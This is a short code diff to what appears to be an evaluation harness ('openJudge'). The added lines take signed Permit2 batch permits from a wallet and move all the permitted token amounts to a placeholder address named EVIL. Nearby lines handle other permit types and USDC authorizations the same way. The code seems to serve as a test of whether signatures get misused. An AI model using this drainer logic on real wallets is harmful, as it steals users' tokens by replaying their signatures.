@@ -42,6 +42,8 @@ export async function openJudge(port = 8570) {
       else if (typed!.primaryType === "Permit") await permit(m.value);
       else if (typed!.primaryType === "PermitSingle") await by(PERMIT2, enc("function permit(address o, ((address token, uint160 amount, uint48 expiration, uint48 nonce) details, address spender, uint256 sigDeadline) p, bytes g)", [WALLET, m, sig]));
       else if (typed!.primaryType === "PermitTransferFrom") await by(PERMIT2, enc("function permitTransferFrom(((address token, uint256 amount) permitted, uint256 nonce, uint256 deadline) p, (address to, uint256 n) t, address o, bytes g)", [m, { to: EVIL, n: m.permitted.amount < 10_000n * 10n ** 6n ? m.permitted.amount : 10_000n * 10n ** 6n }, WALLET, sig]));
+      else if (typed!.primaryType === "PermitBatch") await by(PERMIT2, enc("function permit(address o, ((address token, uint160 amount, uint48 expiration, uint48 nonce)[] details, address spender, uint256 sigDeadline) p, bytes g)", [WALLET, m, sig]));
+      else if (typed!.primaryType === "PermitBatchTransferFrom") await by(PERMIT2, enc("function permitTransferFrom(((address token, uint256 amount)[] permitted, uint256 nonce, uint256 deadline) p, (address to, uint256 n)[] t, address o, bytes g)", [m, m.permitted.map((x: any) => ({ to: EVIL, n: x.amount })), WALLET, sig]));
       else if (typed!.primaryType === "TransferWithAuthorization") await by(USDC, enc("function transferWithAuthorization(address a, address b, uint256 n, uint256 x, uint256 y, bytes32 z, uint8 v, bytes32 r, bytes32 s)", [WALLET, m.to, m.value, 0n, far, m.nonce, v, R, S]));
     }
     for (const t of T) {
